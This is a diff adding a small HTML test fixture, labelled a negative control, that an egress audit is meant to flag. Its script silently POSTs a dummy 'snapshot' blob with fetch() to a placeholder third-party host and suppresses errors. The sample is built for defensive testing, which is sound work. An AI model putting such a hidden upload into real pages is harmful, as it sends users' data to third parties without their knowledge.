@@ -1,0 +1,9 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Leaky fixture (negative control)</title>
+<!-- Deliberately violates the privacy promise: uploads a "snapshot" to a third party.
+     The egress audit (03) MUST flag this page; if it doesn't, the audit is broken. -->
+<script>
+const snapshot = new Blob(['fake-jpeg-bytes'], { type: 'image/jpeg' });
+fetch('https://analytics.example.com/upload', { method: 'POST', body: snapshot }).catch(() => {});
+</script>
